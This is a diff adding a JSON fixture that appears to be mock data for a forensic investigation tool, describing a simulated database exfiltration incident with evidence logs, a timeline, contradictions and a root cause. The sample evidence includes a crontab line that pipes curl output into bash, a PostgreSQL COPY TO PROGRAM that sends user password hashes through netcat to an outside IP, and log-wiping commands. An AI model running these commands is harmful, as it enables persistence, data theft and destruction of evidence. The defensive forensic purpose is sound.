@@ -1,0 +1,341 @@
+[
+  {
+    "caseId": "DCSI-2026-8941",
+    "title": "Operation Phantom Beacon - Production Database Exfiltration",
+    "summary": "Suspicious lateral movement detected across internal VPC terminating in unauthorized database snapshot extraction and log tampering.",
+    "classification": "CRITICAL INCIDENT",
+    "status": "Critical",
+    "threatActor": "UNC-3882 (Suspected External APT)",
+    "targetSystem": "srv-prod-db-cluster-04 (AWS us-east-1)",
+    "createdAt": "2026-08-16T10:40:00Z",
+    "leadAnalyst": "Agent Zero (Lead SOC Forensic Specialist)",
+    "confidenceScore": 94,
+    "metrics": {
+      "totalArtifacts": 6,
+      "reconstructedEvents": 8,
+      "detectedAnomalies": 3
+    },
+    "evidenceArtifacts": [
+      {
+        "id": "ART-8941-01",
+        "caseId": "DCSI-2026-8941",
+        "type": "log",
+        "source": "auth.log / /var/log/secure",
+        "rawContent": "2026-08-16T10:42:15Z auth-svc sshd[14220]: Accepted publickey for user 'deploy-admin' from 198.51.100.44 port 49122 ssh2: RSA SHA256:d8f92a...\n2026-08-16T10:42:18Z auth-svc sudo[14285]: deploy-admin : TTY=pts/1 ; PWD=/home/deploy-admin ; USER=root ; COMMAND=/bin/bash",
+        "uploadedAt": "2026-08-16T11:05:00Z",
+        "parsedEntities": {
+          "timestamps": [
+            "2026-08-16T10:42:15Z",
+            "2026-08-16T10:42:18Z"
+          ],
+          "ipAddresses": [
+            "198.51.100.44"
+          ],
+          "users": [
+            "deploy-admin",
+            "root"
+          ],
+          "systemEvents": [
+            "SSH_LOGIN_ACCEPTED",
+            "SUDO_ROOT_SESSION"
+          ]
+        }
+      },
+      {
+        "id": "ART-8941-02",
+        "caseId": "DCSI-2026-8941",
+        "type": "browser_history",
+        "source": "Admin Workstation Okta IdP Audit Log",
+        "rawContent": "2026-08-16T10:42:16Z Okta-IdP SSO_SESSION_ACTIVE user=\"deploy-admin@corp.internal\" ip=\"10.0.12.98\" user_agent=\"Mozilla/5.0\" location=\"San Francisco, CA\" mfa_status=\"SUCCESS\"",
+        "uploadedAt": "2026-08-16T11:10:00Z",
+        "parsedEntities": {
+          "timestamps": [
+            "2026-08-16T10:42:16Z"
+          ],
+          "ipAddresses": [
+            "10.0.12.98"
+          ],
+          "users": [
+            "deploy-admin@corp.internal"
+          ],
+          "systemEvents": [
+            "OKTA_SSO_AUTHENTICATED"
+          ]
+        }
+      },
+      {
+        "id": "ART-8941-03",
+        "caseId": "DCSI-2026-8941",
+        "type": "file_diff",
+        "source": "etc_crontab_integrity_diff.patch",
+        "rawContent": "--- /etc/crontab.baseline\n+++ /etc/crontab\n+*/10 * * * * root /usr/bin/curl -s https://cdn-telemetry-cache.net/v2/ping | /bin/bash >/dev/null 2>&1",
+        "uploadedAt": "2026-08-16T11:15:20Z",
+        "parsedEntities": {
+          "timestamps": [
+            "2026-08-16T10:47:04Z"
+          ],
+          "ipAddresses": [
+            "cdn-telemetry-cache.net"
+          ],
+          "users": [
+            "root"
+          ],
+          "systemEvents": [
+            "CRON_PERSISTENCE_EVENT"
+          ]
+        }
+      },
+      {
+        "id": "ART-8941-04",
+        "caseId": "DCSI-2026-8941",
+        "type": "log",
+        "source": "postgresql-prod-04.log",
+        "rawContent": "2026-08-16 10:49:12 UTC [21901]: [1-1] user=postgres,db=customers_vault LOG: statement: COPY (SELECT id, email, hashed_pwd FROM users) TO PROGRAM 'gzip | nc -w 3 198.51.100.44 9999';\n2026-08-16 10:49:44 UTC [21901]: FATAL: terminating connection due to disk I/O timeout",
+        "uploadedAt": "2026-08-16T11:22:00Z",
+        "parsedEntities": {
+          "timestamps": [
+            "2026-08-16T10:49:12Z",
+            "2026-08-16T10:49:44Z"
+          ],
+          "ipAddresses": [
+            "198.51.100.44"
+          ],
+          "users": [
+            "postgres"
+          ],
+          "systemEvents": [
+            "DATA_EXFILTRATION_ACTIVITY",
+            "SYSTEM_FATAL_ERROR"
+          ]
+        }
+      },
+      {
+        "id": "ART-8941-05",
+        "caseId": "DCSI-2026-8941",
+        "type": "screenshot",
+        "source": "OCR: AWS GuardDuty Incident Alert Screenshot #GD-89104.png",
+        "rawContent": "[OCR PARSE SUCCESS: AWS GuardDuty]\nType: UnauthorizedAccess:EC2/DataExfiltration\nResource: srv-prod-db-cluster-04\nActor IP: 198.51.100.44 (Netherlands)\nOutbound: 4.82 GB on port 9999",
+        "uploadedAt": "2026-08-16T11:28:10Z",
+        "parsedEntities": {
+          "timestamps": [
+            "2026-08-16T10:49:12Z"
+          ],
+          "ipAddresses": [
+            "198.51.100.44"
+          ],
+          "users": [
+            "srv-prod-db-cluster-04"
+          ],
+          "systemEvents": [
+            "GUARD_DUTY_EXFILTRATION_TRIGGER"
+          ]
+        }
+      },
+      {
+        "id": "ART-8941-06",
+        "caseId": "DCSI-2026-8941",
+        "type": "log",
+        "source": "syslog_kernel_wtmp_tamper.log",
+        "rawContent": "2026-08-16T10:54:02Z host-node audit: rm /var/log/wtmp\n2026-08-16T10:54:03Z host-node auditd.service killed status=9/KILL",
+        "uploadedAt": "2026-08-16T11:35:00Z",
+        "parsedEntities": {
+          "timestamps": [
+            "2026-08-16T10:54:02Z",
+            "2026-08-16T10:54:03Z"
+          ],
+          "ipAddresses": [],
+          "users": [
+            "root"
+          ],
+          "systemEvents": [
+            "ANTI_FORENSICS_TAMPERING"
+          ]
+        }
+      }
+    ],
+    "timelineEvents": [
+      {
+        "id": "EVT-8941-01",
+        "caseId": "DCSI-2026-8941",
+        "timestamp": "2026-08-16T10:42:15Z",
+        "actor": "deploy-admin (compromised key)",
+        "action": "SSH Publickey Ingress via Port 49122",
+        "target": "srv-prod-db-cluster-04",
+        "status": "warning",
+        "confidenceScore": 0.98,
+        "sourceType": "Network",
+        "evidenceIds": [
+          "ART-8941-01"
+        ]
+      },
+      {
+        "id": "EVT-8941-02",
+        "caseId": "DCSI-2026-8941",
+        "timestamp": "2026-08-16T10:42:16Z",
+        "actor": "deploy-admin@corp.internal",
+        "action": "Concurrent Okta SSO Login from California Workstation",
+        "target": "Okta Identity Provider",
+        "status": "failure",
+        "confidenceScore": 0.99,
+        "sourceType": "User Action",
+        "evidenceIds": [
+          "ART-8941-02"
+        ]
+      },
+      {
+        "id": "EVT-8941-03",
+        "caseId": "DCSI-2026-8941",
+        "timestamp": "2026-08-16T10:42:18Z",
+        "actor": "deploy-admin -> root",
+        "action": "Sudo Elevation without MFA Challenge",
+        "target": "/bin/bash (TTY pts/1)",
+        "status": "warning",
+        "confidenceScore": 0.95,
+        "sourceType": "System Logs",
+        "evidenceIds": [
+          "ART-8941-01"
+        ]
+      },
+      {
+        "id": "EVT-8941-04",
+        "caseId": "DCSI-2026-8941",
+        "timestamp": "2026-08-16T10:47:04Z",
+        "actor": "root",
+        "action": "Persistence Injected into /etc/crontab (Telemetry C2 Beacon)",
+        "target": "/etc/crontab",
+        "status": "failure",
+        "confidenceScore": 0.96,
+        "sourceType": "File System",
+        "evidenceIds": [
+          "ART-8941-03"
+        ]
+      },
+      {
+        "id": "EVT-8941-05",
+        "caseId": "DCSI-2026-8941",
+        "timestamp": "2026-08-16T10:49:12Z",
+        "actor": "postgres (invoked by root)",
+        "action": "Raw DB Snapshot Pipe via Netcat Exfiltration (4.82 GB)",
+        "target": "198.51.100.44:9999",
+        "status": "failure",
+        "confidenceScore": 0.99,
+        "sourceType": "Network",
+        "evidenceIds": [
+          "ART-8941-04",
+          "ART-8941-05"
+        ]
+      },
+      {
+        "id": "EVT-8941-06",
+        "caseId": "DCSI-2026-8941",
+        "timestamp": "2026-08-16T10:49:44Z",
+        "actor": "postgres engine",
+        "action": "Database Connection Crash due to Outbound Socket Saturation",
+        "target": "customers_vault schema",
+        "status": "failure",
+        "confidenceScore": 0.92,
+        "sourceType": "System Logs",
+        "evidenceIds": [
+          "ART-8941-04"
+        ]
+      },
+      {
+        "id": "EVT-8941-07",
+        "caseId": "DCSI-2026-8941",
+        "timestamp": "2026-08-16T10:54:02Z",
+        "actor": "root",
+        "action": "Anti-Forensic Log Wiping (/var/log/wtmp deletion)",
+        "target": "/var/log/wtmp",
+        "status": "failure",
+        "confidenceScore": 0.97,
+        "sourceType": "File System",
+        "evidenceIds": [
+          "ART-8941-06"
+        ]
+      },
+      {
+        "id": "EVT-8941-08",
+        "caseId": "DCSI-2026-8941",
+        "timestamp": "2026-08-16T10:54:03Z",
+        "actor": "root (SIGKILL)",
+        "action": "Audit Daemon auditd Forcefully Terminated",
+        "target": "auditd.service",
+        "status": "failure",
+        "confidenceScore": 0.95,
+        "sourceType": "System Logs",
+        "evidenceIds": [
+          "ART-8941-06"
+        ]
+      }
+    ],
+    "contradictionRecords": [
+      {
+        "id": "CTR-8941-01",
+        "caseId": "DCSI-2026-8941",
+        "severity": "high",
+        "description": "Impossible Travel / Concurrent Geolocation Collision: User 'deploy-admin' authenticated to production SSH from Netherlands ASN IP (198.51.100.44) at 10:42:15Z while simultaneously holding an active Okta SSO session from San Francisco (10.0.12.98) at 10:42:16Z (+1 second difference).",
+        "conflictingEventIds": [
+          "EVT-8941-01",
+          "EVT-8941-02"
+        ],
+        "agentNotes": "Flagged by Contradiction Agent: Velocity checks mathematically disprove single-actor travel. Proves credential cloning / exfiltrated private key usage."
+      },
+      {
+        "id": "CTR-8941-02",
+        "caseId": "DCSI-2026-8941",
+        "severity": "medium",
+        "description": "Unregistered Persistence Modification vs CI/CD Baseline: File /etc/crontab was edited directly via root TTY rather than Terraform / Ansible pipeline.",
+        "conflictingEventIds": [
+          "EVT-8941-03",
+          "EVT-8941-04"
+        ],
+        "agentNotes": "Out-of-band file modification bypassing infrastructure-as-code guardrails."
+      },
+      {
+        "id": "CTR-8941-03",
+        "caseId": "DCSI-2026-8941",
+        "severity": "high",
+        "description": "Temporal Discontinuity & Log Tampering: WTMP authentication history and Linux auditd were terminated immediately following data transmission on port 9999.",
+        "conflictingEventIds": [
+          "EVT-8941-05",
+          "EVT-8941-07",
+          "EVT-8941-08"
+        ],
+        "agentNotes": "Definite anti-forensics activity."
+      }
+    ],
+    "rootCauseDiagnosis": {
+      "id": "RCD-8941-01",
+      "caseId": "DCSI-2026-8941",
+      "primaryTrigger": "Exfiltration of deploy-admin SSH private key from unsecured CI/CD artifact runner cache, enabling un-MFA'd bastion bypass from Netherlands proxy IP.",
+      "likelyChainOfEvents": [
+        {
+          "step": 1,
+          "eventId": "EVT-8941-01",
+          "impact": "Unauthorized initial access achieved via compromised RSA private key."
+        },
+        {
+          "step": 2,
+          "eventId": "EVT-8941-03",
+          "impact": "Root privilege escalation executed via passwordless sudo policy."
+        },
+        {
+          "step": 3,
+          "eventId": "EVT-8941-04",
+          "impact": "Persistent secondary C2 beacon established via crontab injection."
+        },
+        {
+          "step": 4,
+          "eventId": "EVT-8941-05",
+          "impact": "Direct database dump of customers_vault schema (4.82 GB) exfiltrated to adversary IP."
+        },
+        {
+          "step": 5,
+          "eventId": "EVT-8941-07",
+          "impact": "Adversary attempted anti-forensics by wiping /var/log/wtmp and killing auditd."
+        }
+      ],
+      "mitigationRecommendation": "1. Immediately revoke and regenerate all deploy-admin SSH keys and IAM access tokens.\n2. Isolate host srv-prod-db-cluster-04 from the VPC and capture volatile memory dump.\n3. Enforce FIDO2 WebAuthn hardware MFA for all sudo elevations.\n4. Disallow raw socket outbound traffic over port 9999 via SG egress rules."
+    }
+  }
+]
